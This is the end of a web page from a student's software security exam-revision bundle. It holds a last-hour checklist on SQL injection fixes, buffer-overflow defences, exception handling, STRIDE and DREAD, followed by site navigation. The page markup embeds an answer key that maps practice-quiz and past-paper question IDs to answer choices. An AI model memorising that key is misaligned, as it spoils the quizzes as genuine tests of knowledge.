+<li>Memorise: pillars, STRIDE, DREAD, CI4AM, CIA, factors (know, have, are), vertical vs horizontal, IDOR/BOLA/MFLAC/BFLA, checked/unchecked/system, the nine authentication fixes.</li>
+<li>Be able to write by hand: a parameterised query in Python and PHP; <code>fgets</code> and <code>strncpy</code> fixes; a try/catch/finally block; a role check.</li>
+<li>Trace three code snippets (Python try/finally, Java, C return code).</li>
+<li>Know the group’s system: five controls and the before and after attacks.</li>
+<li>Compare static vs dynamic and two tools with advantages and disadvantages.</li>
+</ol>
+<aside class="study-callout" data-kind="recall"><strong>Summary</strong><ol>
+<li>SQLi: parameterised queries. Overflow: bounded copies, canary, ASLR, NX. Exceptions: catch specific, <code>finally</code> always runs, no stack traces.</li>
+<li>Chapters 6 and 8: server-side authorisation everywhere; nine authentication fixes; MFA.</li>
+<li>Risk: STRIDE names, DREAD scores (average of five), probability x impact.</li>
+<li>For every scenario: vulnerability, impact, two mitigations, fixed code.</li>
+</ol></aside> </article> <nav class="study-bundle-pager" aria-label="Chapter navigation" data-pagefind-ignore> <a class="study-pager-link study-pager-previous" href="/study/software-security/chapters/lab-01-lab-work-overview/"> <span>Previous chapter</span> <strong>← Lab work overview</strong> </a> <a class="study-pager-link study-pager-next" href="/study/software-security/chapters/extra-supplementary-web-vulnerabilities/"> <span>Next chapter</span> <strong>Chapter 9: Web vulnerabilities in the past papers (supplementary) →</strong> </a> </nav>  </div> </div> <aside class="study-rail study-rail-right"> <nav class="study-page-toc" aria-label="On this page" data-study-toc-panel><h2>On this page</h2><ul class="study-toc-list"><li><a href="#chapter-objectives" data-toc-link="chapter-objectives">Chapter objectives</a></li><li><a href="#0-tip-map-and-priority" data-toc-link="0-tip-map-and-priority">0. Tip map and priority</a></li><li><a href="#1-two-programming-types-python-and-php" data-toc-link="1-two-programming-types-python-and-php">1. Two programming types: Python and PHP</a></li><li><a href="#2-signature" data-toc-link="2-signature">2. “Signature”</a></li><li><a href="#3-sql-injection-full-notes" data-toc-link="3-sql-injection-full-notes">3. SQL injection (full notes)</a></li><li><a href="#4-buffer-overflow-full-notes" data-toc-link="4-buffer-overflow-full-notes">4. Buffer overflow (full notes)</a></li><li><a href="#5-exceptions-return-codes-and-reading-code" data-toc-link="5-exceptions-return-codes-and-reading-code">5. Exceptions, return codes and reading code</a></li><li class="study-toc-subheading"><a href="#51-concepts" data-toc-link="51-concepts">5.1 Concepts</a></li><li class="study-toc-subheading"><a href="#52-how-to-read-if--else--catch--finally" data-toc-link="52-how-to-read-if--else--catch--finally">5.2 How to read if / else / catch / finally</a></li><li class="study-toc-subheading"><a href="#53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers" data-toc-link="53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers">5.3 Lab 7 (return codes in C, exceptions in C++), suggested answers</a></li><li><a href="#6-the-labs" data-toc-link="6-the-labs">6. The labs</a></li><li><a href="#7-assignment-2-topics-that-return-in-the-final" data-toc-link="7-assignment-2-topics-that-return-in-the-final">7. Assignment 2 topics that return in the final</a></li><li><a href="#8-rbac-and-access-control-chapter-6-condensed" data-toc-link="8-rbac-and-access-control-chapter-6-condensed">8. RBAC and access control (Chapter 6, condensed)</a></li><li><a href="#9-broken-authentication-chapter-8-condensed" data-toc-link="9-broken-authentication-chapter-8-condensed">9. Broken authentication (Chapter 8, condensed)</a></li><li><a href="#10-static-vs-dynamic-analysis-and-tools" data-toc-link="10-static-vs-dynamic-analysis-and-tools">10. Static vs dynamic analysis and tools</a></li><li><a href="#11-risk-stride-and-dread" data-toc-link="11-risk-stride-and-dread">11. Risk: STRIDE and DREAD</a></li><li><a href="#12-scenario-and-code-questions-what-to-look-for" data-toc-link="12-scenario-and-code-questions-what-to-look-for">12. Scenario and code questions: what to look for</a></li><li><a href="#13-last-hour-checklist" data-toc-link="13-last-hour-checklist">13. Last-hour checklist</a></li></ul></nav> </aside> </div> </div> <dialog id="study-subject-nav" class="study-nav-dialog" data-study-nav-dialog aria-labelledby="study-nav-dialog-title"> <div class="study-nav-dialog-head"> <div> <span class="study-nav-dialog-kicker">Subject workspace</span> <strong id="study-nav-dialog-title">Software Security</strong> </div> <button type="button" class="study-nav-dialog-close" data-study-nav-close aria-label="Close subject navigation"> <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="M18 6 6 18"></path><path d="m6 6 12 12"></path> </svg> </button> </div> <div class="study-nav-dialog-body"> <nav class="study-subject-nav" aria-label="Subject navigation"> <a class="study-nav-primary" href="/study/software-security/">
+Overview
+</a> <details class="study-nav-group" open> <summary> <span>Lectures</span> <span class="study-nav-count">8</span> </summary> <ol class="study-nav-list"> <li> <a href="/study/software-security/chapters/01-overview-and-risk-management/"> <span class="study-nav-number"> 01 </span> <span>Chapter 1: Overview and risk management</span> </a> </li><li> <a href="/study/software-security/chapters/02-secure-sdlc-and-standards/"> <span class="study-nav-number"> 02 </span> <span>Chapter 2: Secure SDLC and standards</span> </a> </li><li> <a href="/study/software-security/chapters/03-handling-input-and-sql-injection/"> <span class="study-nav-number"> 03 </span> <span>Chapter 3: Handling input and SQL injection</span> </a> </li><li> <a href="/study/software-security/chapters/04-static-analysis/"> <span class="study-nav-number"> 04 </span> <span>Chapter 4: Static analysis</span> </a> </li><li> <a href="/study/software-security/chapters/05-buffer-overflow/"> <span class="study-nav-number"> 05 </span> <span>Chapter 5: Buffer overflow</span> </a> </li><li> <a href="/study/software-security/chapters/06-broken-access-control/"> <span class="study-nav-number"> 06 </span> <span>Chapter 6: Broken access control</span> </a> </li><li> <a href="/study/software-security/chapters/07-error-and-exception-handling/"> <span class="study-nav-number"> 07 </span> <span>Chapter 7: Error and exception handling</span> </a> </li><li> <a href="/study/software-security/chapters/08-broken-authentication/"> <span class="study-nav-number"> 08 </span> <span>Chapter 8: Broken authentication</span> </a> </li> </ol> </details><details class="study-nav-group" open> <summary> <span>Labs</span> <span class="study-nav-count">1</span> </summary> <ol class="study-nav-list"> <li> <a href="/study/software-security/chapters/lab-01-lab-work-overview/"> <span class="study-nav-number"> 01 </span> <span>Lab work overview</span> </a> </li> </ol> </details><details class="study-nav-group" open> <summary> <span>Exam prep</span> <span class="study-nav-count">6</span> </summary> <ol class="study-nav-list"> <li> <a class="is-active" href="/study/software-security/chapters/extra-final-exam-notes/" aria-current="page"> <span class="study-nav-number"> 01 </span> <span>Final exam notes</span> </a> </li><li> <a href="/study/software-security/chapters/extra-supplementary-web-vulnerabilities/"> <span class="study-nav-number"> 02 </span> <span>Chapter 9: Web vulnerabilities in the past papers (supplementary)</span> </a> </li><li> <a href="/study/software-security/chapters/extra-assignment-2-secured-system/"> <span class="study-nav-number"> 03 </span> <span>Chapter 10: Assignment 2, the secured system</span> </a> </li><li> <a href="/study/software-security/chapters/extra-final-exam-focus/"> <span class="study-nav-number"> 04 </span> <span>Chapter 11: Final exam focus</span> </a> </li><li> <a href="/study/software-security/chapters/extra-mock-final-paper/"> <span class="study-nav-number"> 05 </span> <span>Chapter 12: Mock final paper</span> </a> </li><li> <a href="/study/software-security/chapters/extra-one-page-cheat-sheet/"> <span class="study-nav-number"> 06 </span> <span>Chapter 13: One-page cheat sheet</span> </a> </li> </ol> </details> <details class="study-nav-group" open> <summary> <span>Study tools</span> </summary> <ul class="study-nav-list"> <li> <a href="/study/software-security/exam-analysis/"> <span>Exam analysis</span> </a> </li><li> <a href="/study/software-security/past-papers/"> <span>Past papers</span> </a> </li><li> <a href="/study/software-security/quiz/"> <span>Practice quizzes</span> </a> </li><li> <a href="/study/software-security/flashcards/"> <span>Flashcards</span> </a> </li><li> <a href="/study/software-security/sources/"> <span>Sources</span> </a> </li> </ul> </details> </nav> <section class="study-progress" data-study-progress data-subject-id="software-security" data-quiz-total="118" data-card-total="72" data-quiz-answers="{&#34;ss-q-001&#34;:0,&#34;ss-q-002&#34;:0,&#34;ss-q-003&#34;:0,&#34;ss-q-004&#34;:0,&#34;ss-q-005&#34;:0,&#34;ss-q-006&#34;:0,&#34;ss-q-007&#34;:0,&#34;ss-q-008&#34;:0,&#34;ss-q-009&#34;:0,&#34;ss-q-010&#34;:0,&#34;ss-q-011&#34;:0,&#34;ss-q-012&#34;:0,&#34;ss-q-013&#34;:0,&#34;ss-q-014&#34;:0,&#34;ss-q-015&#34;:0,&#34;ss-q-016&#34;:0,&#34;ss-q-017&#34;:0,&#34;ss-q-018&#34;:0,&#34;ss-q-019&#34;:0,&#34;ss-q-020&#34;:0,&#34;ss-q-021&#34;:0,&#34;ss-q-022&#34;:0,&#34;ss-q-023&#34;:0,&#34;ss-q-024&#34;:0,&#34;ss-q-025&#34;:0,&#34;ss-q-026&#34;:0,&#34;ss-q-027&#34;:0,&#34;ss-q-028&#34;:0,&#34;ss-q-029&#34;:0,&#34;ss-q-030&#34;:0,&#34;ss-q-031&#34;:0,&#34;ss-q-032&#34;:0,&#34;ss-q-033&#34;:0,&#34;ss-q-034&#34;:0,&#34;ss-q-035&#34;:0,&#34;ss-q-036&#34;:0,&#34;ss-q-037&#34;:0,&#34;ss-q-038&#34;:0,&#34;ss-q-039&#34;:0,&#34;ss-q-040&#34;:0,&#34;ss-q-041&#34;:0,&#34;ss-q-042&#34;:0,&#34;ss-q-043&#34;:0,&#34;ss-q-044&#34;:0,&#34;ss-q-045&#34;:0,&#34;ss-q-046&#34;:0,&#34;ss-q-047&#34;:0,&#34;pp-sem1-2526-q01&#34;:2,&#34;pp-sem1-2526-q02&#34;:2,&#34;pp-sem1-2526-q03&#34;:3,&#34;pp-sem1-2526-q04&#34;:1,&#34;pp-sem1-2526-q05&#34;:1,&#34;pp-sem1-2526-q06&#34;:1,&#34;pp-sem1-2526-q07&#34;:1,&#34;pp-sem1-2526-q08&#34;:1,&#34;pp-sem1-2526-q09&#34;:1,&#34;pp-sem1-2526-q10&#34;:2,&#34;pp-sem1-2526-q11&#34;:1,&#34;pp-sem1-2526-q12&#34;:1,&#34;pp-sem1-2526-q13&#34;:1,&#34;pp-sem1-2526-q14&#34;:3,&#34;pp-sem1-2526-q15&#34;:1,&#34;pp-sem2-2425-q01&#34;:1,&#34;pp-sem2-2425-q02&#34;:1,&#34;pp-sem2-2425-q03&#34;:3,&#34;pp-sem2-2425-q05&#34;:3,&#34;pp-sem2-2425-q06&#34;:0,&#34;pp-sem2-2425-q07&#34;:2,&#34;pp-sem2-2425-q08&#34;:0,&#34;pp-sem2-2425-q09&#34;:1,&#34;pp-sem2-2425-q10&#34;:3,&#34;pp-sem2-2425-q11&#34;:0,&#34;pp-sem2-2425-q12&#34;:0,&#34;pp-sem2-2425-q13&#34;:1,&#34;pp-sem2-2425-q14&#34;:1,&#34;pp-sem2-2425-q15&#34;:0,&#34;pp-sem2-2526-q01&#34;:2,&#34;pp-sem2-2526-q02&#34;:3,&#34;pp-sem2-2526-q03&#34;:1,&#34;pp-sem2-2526-q04&#34;:2,&#34;pp-sem2-2526-q05&#34;:2,&#34;pp-sem2-2526-q06&#34;:2,&#34;pp-sem2-2526-q07&#34;:1,&#34;pp-sem2-2526-q08&#34;:0,&#34;pp-sem2-2526-q09&#34;:0,&#34;pp-sem2-2526-q10&#34;:0,&#34;pp-sem2-2526-q11&#34;:1,&#34;pp-sem2-2526-q12&#34;:3,&#34;pp-sem2-2526-q13&#34;:0,&#34;pp-sem2-2526-q14&#34;:2,&#34;pp-sem2-2526-q15&#34;:1,&#34;ss-q-new-001&#34;:0,&#34;ss-q-new-002&#34;:0,&#34;ss-q-new-003&#34;:0,&#34;ss-q-new-004&#34;:0,&#34;ss-q-new-005&#34;:0,&#34;ss-q-new-006&#34;:0,&#34;ss-q-new-007&#34;:0,&#34;ss-q-new-008&#34;:0,&#34;ss-q-new-009&#34;:0,&#34;ss-q-new-010&#34;:0,&#34;ss-q-ch1-001&#34;:0,&#34;ss-q-ch1-002&#34;:0,&#34;ss-q-ch1-003&#34;:3,&#34;ss-q-ch1-004&#34;:0,&#34;ss-q-ch1-005&#34;:0,&#34;ss-q-ch1-006&#34;:3,&#34;ss-q-rev-001&#34;:0,&#34;ss-q-rev-002&#34;:0,&#34;ss-q-rev-003&#34;:0,&#34;ss-q-rev-004&#34;:0,&#34;ss-q-rev-005&#34;:0,&#34;ss-q-rev-006&#34;:0,&#34;ss-q-rev-007&#34;:0,&#34;ss-q-rev-008&#34;:0,&#34;ss-q-rev-009&#34;:0,&#34;ss-q-rev-010&#34;:0,&#34;ss-q-rev-011&#34;:0}" data-card-ids="[&#34;ss-fc-001&#34;,&#34;ss-fc-002&#34;,&#34;ss-fc-003&#34;,&#34;ss-fc-004&#34;,&#34;ss-fc-005&#34;,&#34;ss-fc-006&#34;,&#34;ss-fc-007&#34;,&#34;ss-fc-008&#34;,&#34;ss-fc-009&#34;,&#34;ss-fc-010&#34;,&#34;ss-fc-011&#34;,&#34;ss-fc-012&#34;,&#34;ss-fc-013&#34;,&#34;ss-fc-014&#34;,&#34;ss-fc-015&#34;,&#34;ss-fc-016&#34;,&#34;ss-fc-017&#34;,&#34;ss-fc-018&#34;,&#34;ss-fc-019&#34;,&#34;ss-fc-020&#34;,&#34;ss-fc-021&#34;,&#34;ss-fc-022&#34;,&#34;ss-fc-023&#34;,&#34;ss-fc-024&#34;,&#34;ss-fc-025&#34;,&#34;ss-fc-026&#34;,&#34;ss-fc-027&#34;,&#34;ss-fc-028&#34;,&#34;ss-fc-029&#34;,&#34;ss-fc-030&#34;,&#34;ss-fc-031&#34;,&#34;ss-fc-032&#34;,&#34;ss-fc-033&#34;,&#34;ss-fc-034&#34;,&#34;ss-fc-035&#34;,&#34;ss-fc-036&#34;,&#34;ss-fc-037&#34;,&#34;ss-fc-038&#34;,&#34;ss-fc-039&#34;,&#34;ss-fc-040&#34;,&#34;ss-fc-041&#34;,&#34;ss-fc-042&#34;,&#34;ss-fc-043&#34;,&#34;ss-fc-044&#34;,&#34;ss-fc-045&#34;,&#34;ss-fc-046&#34;,&#34;ss-fc-047&#34;,&#34;ss-fc-048&#34;,&#34;ss-fc-049&#34;,&#34;ss-fc-050&#34;,&#34;ss-fc-051&#34;,&#34;ss-fc-052&#34;,&#34;ss-fc-053&#34;,&#34;ss-fc-054&#34;,&#34;ss-fc-055&#34;,&#34;ss-fc-056&#34;,&#34;ss-fc-057&#34;,&#34;ss-fc-058&#34;,&#34;ss-fc-059&#34;,&#34;ss-fc-060&#34;,&#34;ss-fc-061&#34;,&#34;ss-fc-062&#34;,&#34;ss-fc-063&#34;,&#34;ss-fc-064&#34;,&#34;ss-fc-065&#34;,&#34;ss-fc-066&#34;,&#34;ss-fc-067&#34;,&#34;ss-fc-068&#34;,&#34;ss-fc-069&#34;,&#34;ss-fc-070&#34;,&#34;ss-fc-071&#34;,&#34;ss-fc-072&#34;]" aria-label="Your revision progress"> <h2>Your progress</h2> <p class="study-progress-empty" data-progress-empty>
+No saved progress yet. Quiz answers and flashcard marks stay in this
+    browser.
+</p> <dl class="study-progress-stats" data-progress-stats hidden> <div data-progress-quiz-row> <dt>Quiz</dt> <dd data-progress-quiz></dd> </div> <div data-progress-cards-row> <dt>Flashcards</dt> <dd data-progress-cards></dd> </div> </dl> </section> <details class="study-page-toc study-page-toc-inline" open data-study-toc-panel><summary>On this page</summary><nav aria-label="On this page"><ul class="study-toc-list"><li><a href="#chapter-objectives" data-toc-link="chapter-objectives">Chapter objectives</a></li><li><a href="#0-tip-map-and-priority" data-toc-link="0-tip-map-and-priority">0. Tip map and priority</a></li><li><a href="#1-two-programming-types-python-and-php" data-toc-link="1-two-programming-types-python-and-php">1. Two programming types: Python and PHP</a></li><li><a href="#2-signature" data-toc-link="2-signature">2. “Signature”</a></li><li><a href="#3-sql-injection-full-notes" data-toc-link="3-sql-injection-full-notes">3. SQL injection (full notes)</a></li><li><a href="#4-buffer-overflow-full-notes" data-toc-link="4-buffer-overflow-full-notes">4. Buffer overflow (full notes)</a></li><li><a href="#5-exceptions-return-codes-and-reading-code" data-toc-link="5-exceptions-return-codes-and-reading-code">5. Exceptions, return codes and reading code</a></li><li class="study-toc-subheading"><a href="#51-concepts" data-toc-link="51-concepts">5.1 Concepts</a></li><li class="study-toc-subheading"><a href="#52-how-to-read-if--else--catch--finally" data-toc-link="52-how-to-read-if--else--catch--finally">5.2 How to read if / else / catch / finally</a></li><li class="study-toc-subheading"><a href="#53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers" data-toc-link="53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers">5.3 Lab 7 (return codes in C, exceptions in C++), suggested answers</a></li><li><a href="#6-the-labs" data-toc-link="6-the-labs">6. The labs</a></li><li><a href="#7-assignment-2-topics-that-return-in-the-final" data-toc-link="7-assignment-2-topics-that-return-in-the-final">7. Assignment 2 topics that return in the final</a></li><li><a href="#8-rbac-and-access-control-chapter-6-condensed" data-toc-link="8-rbac-and-access-control-chapter-6-condensed">8. RBAC and access control (Chapter 6, condensed)</a></li><li><a href="#9-broken-authentication-chapter-8-condensed" data-toc-link="9-broken-authentication-chapter-8-condensed">9. Broken authentication (Chapter 8, condensed)</a></li><li><a href="#10-static-vs-dynamic-analysis-and-tools" data-toc-link="10-static-vs-dynamic-analysis-and-tools">10. Static vs dynamic analysis and tools</a></li><li><a href="#11-risk-stride-and-dread" data-toc-link="11-risk-stride-and-dread">11. Risk: STRIDE and DREAD</a></li><li><a href="#12-scenario-and-code-questions-what-to-look-for" data-toc-link="12-scenario-and-code-questions-what-to-look-for">12. Scenario and code questions: what to look for</a></li><li><a href="#13-last-hour-checklist" data-toc-link="13-last-hour-checklist">13. Last-hour checklist</a></li></ul></nav></details> </div> </dialog> </div>  </main> <footer class="wrap footer"> <span>kyvrtseu</span> <a href="https://github.com/WhitePaper233/yukina" rel="noreferrer">Built on Yukina’s MIT-licensed foundation</a> </footer> <dialog id="site-search" aria-labelledby="search-title"> <div class="dialog-head"> <h2 id="search-title">Search hikki の blog</h2> <form method="dialog"><button type="submit">Close</button></form> </div> <label class="sr-only" for="site-query">Search writing and study materials</label> <input class="hub-filter-control" id="site-query" type="search" placeholder="Search writing and study materials"> <ul class="search-results"> <li data-result data-terms="{&#34;title&#34;:&#34;apoorvctf&#34;,&#34;description&#34;:&#34;the question is about aes-ecb plaintext recovery. it is a cryptographic attack that exploits the weaknesses of the ecb mode.&#34;,&#34;href&#34;:&#34;/2025/03/05/apoorvctf/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;aes-ecb&#34;]}">  <a href="/2025/03/05/ApoorvCTF/">ApoorvCTF</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;nowruz-1404&#34;,&#34;description&#34;:&#34;nowruz 1404 is an online jeopardy-style capture the flag competition organized by the flagmotori team. i played this ctf under re:un10n team and got 10th place. this writeup will cover the crypto challenges only.&#34;,&#34;href&#34;:&#34;/2025/05/01/nowruz-1404/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;predicting python urandom&#34;,&#34;rsa&#34;]}">  <a href="/2025/05/01/Nowruz-1404/">Nowruz-1404</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;cryptohack&#34;,&#34;href&#34;:&#34;/2024/12/23/cryptohack/&#34;,&#34;kind&#34;:&#34;writing&#34;,&#34;category&#34;:&#34;notes&#34;,&#34;tags&#34;:[&#34;cryptohack&#34;]}">  <a href="/2024/12/23/Cryptohack/">CryptoHack</a> <small>Writing</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;pwn - rop (deadface ctf 2025)&#34;,&#34;description&#34;:&#34;i will make a slight change on how the article will be. instead of one ctf per article, i will make one challenge per article. this will ensure to ease my future writeup reference.&#34;,&#34;href&#34;:&#34;/2025/10/26/pwn1-deadface2025/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;rop&#34;,&#34;ret2libc&#34;]}">  <a href="/2025/10/26/pwn1-deadface2025/">PWN - ROP (Deadface CTF 2025)</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;wargamesmy 2024&#34;,&#34;description&#34;:&#34;writeup for the challenges that i solved in wargames.my 2024. this is my first time participating in wmgy and we solved some solvable challenges.&#34;,&#34;href&#34;:&#34;/2024/12/30/wargamesmy-2024/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;]}">  <a href="/2024/12/30/wargamesMY-2024/">WargamesMY 2024</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;rsa-notes&#34;,&#34;description&#34;:&#34;a practical reference for recognizing a weakness, choosing an attack, and checking the result.&#34;,&#34;href&#34;:&#34;/2026/10/24/rsa-notes/&#34;,&#34;kind&#34;:&#34;writing&#34;,&#34;category&#34;:&#34;notes&#34;,&#34;tags&#34;:[&#34;rsa&#34;,&#34;crypto&#34;]}">  <a href="/2026/10/24/rsa-notes/">rsa-notes</a> <small>Writing</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;computer forensics&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5223 computer forensics, session 1 of 3. covers digital forensics foundations and law, the first responder sop, the investigation methodology, digital evidence, policies, ethics and tools, and data acquisition. built only from the lecture slides supplied for this session.&#34;,&#34;href&#34;:&#34;/study/computer-forensics/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/computer-forensics/">Computer Forensics</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;information security management&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb4122 information security management. covers laws and ethics, security policy, frameworks and models, seta programmes, contingency planning, incident response, bia, bcp and drp, plus a supplementary chapter on risk management and audit. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/information-security-management/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/information-security-management/">Information Security Management</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;malware analysis&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5213 malware analysis. covers malware types and lab setup, files and virtual memory, the pe format and rva, windows apis, packers, persistence, network communication, injection, hooking and rootkits, analysis workflow and classification, maldocs and scripting malware, plus the labs and six past papers answered interactively.&#34;,&#34;href&#34;:&#34;/study/malware-analysis/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/malware-analysis/">Malware Analysis</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;network security&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb3123 network security. covers security concepts, web and transport-layer security (tls, ssh), e-mail and dns security, ipsec, network attacks, firewalls, ids and ips, network access control, wireless and mobile security, and cloud security. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/network-security/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/network-security/">Network Security</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;software security&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5113 software security. covers security pillars and touchpoints, secure sdlc and owasp samm, input validation and sql injection, static analysis, buffer overflow, broken access control, exception handling and broken authentication. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/software-security/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/software-security/">Software Security</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;technology entrepreneurship&#34;,&#34;description&#34;:&#34;final-exam preparation for cgeb4123 technology entrepreneurship, based on byers, dorf and nelson's technology ventures and the lecturer's exam briefing. covers entrepreneurship and capital, opportunities and innovation, the business model canvas and value proposition canvas, the six forces, marketing and the chasm, licensing and sources of capital, with interactive mcqs and section b case practice.&#34;,&#34;href&#34;:&#34;/study/technology-entrepreneurship/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;entrepreneurship&#34;}">  <a href="/study/technology-entrepreneurship/">Technology Entrepreneurship</a> <small>Study bundle · unverified</small>  </li> </ul> <p id="search-empty" role="status" hidden>No matching results.</p> </dialog> <script type="module" src="/_astro/PrototypeLayout.astro_astro_type_script_index_0_lang.XxEhAqQu.js"></script> </body> </html>
